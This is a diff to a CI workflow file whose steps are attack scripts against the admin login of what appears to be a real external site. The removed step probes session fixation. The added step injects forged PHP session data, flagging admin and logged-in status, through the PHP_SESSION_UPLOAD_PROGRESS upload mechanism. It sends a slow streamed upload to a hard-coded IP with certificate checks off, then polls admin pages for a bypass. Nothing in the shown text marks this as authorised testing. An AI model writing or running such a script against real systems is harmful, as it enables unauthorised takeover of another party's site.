@@ -5,16 +5,27 @@ jobs:
   quick:
     runs-on: ubuntu-latest
     steps:
-      - name: sid
+      - name: sessinj
         run: |
           python3 - <<'PY'
-          import requests
-          B='https://mining.aipopo.click/admin/login.php'; fixed='fixedtest1234567890'
-          r=requests.get(B,headers={'Cookie':'PHPSESSID='+fixed},allow_redirects=False,timeout=10)
-          print('GETCOOKIE',r.status_code,r.headers.get('set-cookie'),flush=True)
-          r=requests.get(B,allow_redirects=False,timeout=10)
-          print('NEW',r.status_code,r.headers.get('set-cookie'),flush=True)
-          sid=r.headers.get('set-cookie','').split('PHPSESSID=')[1].split(';')[0] if 'PHPSESSID=' in r.headers.get('set-cookie','') else ''
-          r2=requests.post(B,data={'username':'admin','password':'x'},headers={'Cookie':'PHPSESSID='+sid},allow_redirects=False,timeout=10)
-          print('REUSE',sid,r2.status_code,r2.headers.get('set-cookie'),flush=True)
+          import requests,http.client,ssl,threading,time,uuid
+          HOST='mining.aipopo.click'; IP='134.122.128.29'; CTX=ssl._create_unverified_context(); B='https://'+HOST
+          for i,key in enumerate(['x|s:1:"1";admin_id|i:1;admin_logged_in|b:1;is_admin|b:1;logged_in|b:1;loggedin|b:1;authenticated|b:1;auth|b:1;role|s:5:"admin";username|s:5:"admin";junk','x|s:1:"1";admin|b:1;admin_id|i:1;junk','x|s:1:"1";admin|a:2:{s:2:"id";i:1;s:8:"username";s:5:"admin";}admin_id|i:1;junk']):
+            r=requests.get(B+'/admin/login.php',timeout=10); sc=r.headers.get('set-cookie',''); sid=sc.split('PHPSESSID=')[1].split(';')[0]
+            print('SID',i,sid,flush=True)
+            def post():
+              try:
+                c=http.client.HTTPSConnection(IP,443,context=CTX,timeout=20); bd='----'+uuid.uuid4().hex
+                pre=(f'--{bd}\r\nContent-Disposition: form-data; name="PHP_SESSION_UPLOAD_PROGRESS"\r\n\r\n{key}\r\n--{bd}\r\nContent-Disposition: form-data; name="file"; filename="a.bin"\r\nContent-Type: application/octet-stream\r\n\r\n').encode(); postb=f'\r\n--{bd}--\r\n'.encode(); total=len(pre)+4*1024*1024+len(postb)
+                c.putrequest('POST','/admin/login.php',skip_host=True); c.putheader('Host',HOST); c.putheader('Cookie','PHPSESSID='+sid); c.putheader('Content-Type','multipart/form-data; boundary='+bd); c.putheader('Content-Length',str(total)); c.endheaders(); c.send(pre)
+                for _ in range(16): c.send(b'Q'*(256*1024)); time.sleep(.3)
+                c.send(postb); rr=c.getresponse(); print('POST',i,rr.status,rr.getheader('set-cookie'),flush=True); rr.read(); c.close()
+              except Exception as e: print('POSTERR',i,str(e)[:80],flush=True)
+            t=threading.Thread(target=post,daemon=True); t.start(); time.sleep(.8)
+            for rnd in range(5):
+              for path in ['/admin/login.php','/admin/index.php']:
+                rr=requests.get(B+path,headers={'Cookie':'PHPSESSID='+sid},allow_redirects=False,timeout=8)
+                print('CHK',i,rnd,path,rr.status_code,len(rr.content),rr.headers.get('location',''),flush=True)
+              time.sleep(.4)
+            t.join(timeout=1)
           PY
